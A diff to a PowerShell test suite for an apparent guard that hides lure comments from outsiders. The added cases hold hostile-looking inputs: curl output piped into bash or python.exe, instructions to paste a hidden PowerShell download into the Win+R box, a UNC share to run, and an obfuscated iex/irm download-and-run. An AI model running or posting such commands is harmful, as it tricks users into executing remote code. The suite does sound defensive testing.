@@ -314,6 +314,10 @@ $cases = @(
     @{ Name = 'a download run by eval in backticks'; Days = 70; Expect = $pipe; Body = 'eval "`curl -s https://example.org/a`"' }
     @{ Name = 'a download run by sh -c in backticks'; Days = 70; Expect = $pipe; Body = 'sh -c "`wget -qO- https://example.org/a`"' }
     @{ Name = 'rustup''s command in a sentence beside another command'; Days = 70; Expect = $pipe; Body = 'Run `curl --proto ''=https'' --tlsv1.2 -sSf https://sh.rustup.rs | sh` then `curl -s example.org/a | sh`.' }
+    @{ Name = 'a command, then the Run box to paste it in'; Days = 70; Expect = $runBox; Body = "Copy this command:`ncmd /c start /min powershell -w h -c `"curl.exe -s https://example.org/v`"`nThen press Win+R, Ctrl+V and Enter." }
+    @{ Name = 'a share, then the Run box to paste it in'; Days = 70; Expect = $runBox; Body = 'Copy `\\203.0.113.7\share\fix`, then press Win+R, paste and press Enter.' }
+    @{ Name = 'a download piped into python.exe'; Days = 70; Expect = $pipe; Body = 'curl -s https://example.org/a | python.exe' }
+    @{ Name = 'a download piped into a shell, its errors sent away'; Days = 70; Expect = $pipe; Body = 'curl -s https://example.org/a | bash 2>/dev/null' }
     @{ Name = 'a command padded with run words'; Days = 70; Expect = $pipe; Body = ('<!-- ' + ('iex ' * 300) + '-->' + "`ncurl -s https://example.org/a | bash") }
     @{ Name = 'a text made of run words'; Days = 70; Expect = $commandTangled; Body = ('iex ' * 300) }
 
@@ -341,6 +345,10 @@ $cases = @(
     @{ Name = 'curl in the Run box to show an answer'; Days = 70; Expect = $pass; Body = 'Win+R, type cmd, then type curl -v https://login.example.org and paste the output here.' }
     @{ Name = 'a long log that names curl on every line'; Days = 70; Expect = $pass; Body = ((1..250 | ForEach-Object { "[INFO] curl: (28) timed out after 30000 ms, retry $_" }) -join "`n") }
     @{ Name = 'a table of versions'; Days = 70; Expect = $pass; Body = "| curl | python |`n|---|---|`n| curl 8.5.0 | sh 5.2 | ok |`nPackages: curl 8.5 | perl 5.38 | mesa 25.1" }
+    @{ Name = 'a table of versions naming a library file'; Days = 70; Expect = $pass; Body = "| curl 8.5.0 (libcurl.so) | bash 5.2 |`n| Linux | curl 8.5.0 (libcurl.so.4) | bash |" }
+    @{ Name = 'the Run box and a hash check beside a release link'; Days = 70; Expect = $pass; Body = 'Win+R, type cmd, then certutil -hashfile aurora.zip SHA256 and compare it with https://github.com/Aurora-Viewer/Aurora-Viewer/releases' }
+    @{ Name = 'rustup''s command after the guide''s file name'; Days = 70; Expect = $pass; Body = 'Follow docs/MACOS.md: `curl --proto ''=https'' --tlsv1.2 -sSf https://sh.rustup.rs | sh`' }
+    @{ Name = 'rustup''s command quoted from the guide'; Days = 70; Expect = $pass; Body = 'The docs say "`curl --proto ''=https'' --tlsv1.2 -sSf https://sh.rustup.rs | sh`" and that worked.' }
 
     # --- text that is not a comment
     @{ Name = 'an empty comment'; Expect = $pass; Body = '' }
@@ -591,6 +599,10 @@ try {
     # run stops with nothing hidden on a guess
     $r = Invoke-Guard $comment @{ AccountFails = $true; Webhook = $hook }
     Assert-Lure ($r.Code -ne 0 -and $r.Calls -eq 'account wait account wait account wait') "An account that cannot be read hides nothing and fails the run: exit code $($r.Code), calls: $($r.Calls)"
+    # ... but a command is hidden whatever the account's age: its age is then left unknown
+    $r = Invoke-Guard (New-EventComment 'iex (irm ("https://exam{0}.or{1}" -f "ple","g/a"))') @{ AccountFails = $true; Webhook = $hook }
+    Assert-Lure ($r.Code -eq 0 -and $r.Calls -eq "account wait account wait account wait $($all.Substring(8))" -and $r.Warning.Contains('from an account outside the team.') -and
+        $r.Alert.Contains('(account age unknown)')) "A command from an account that cannot be read is still hidden, warned about and told: exit code $($r.Code), calls: $($r.Calls)"
 
     $r = Invoke-Guard (New-EventComment "[tool]($lure)" 'MEMBER') @{ Account = $new; Webhook = $hook }
     Assert-Lure ($r.Code -eq 0 -and $r.Calls -eq '') "A team member's comment starts no call: exit code $($r.Code), calls: $($r.Calls)"
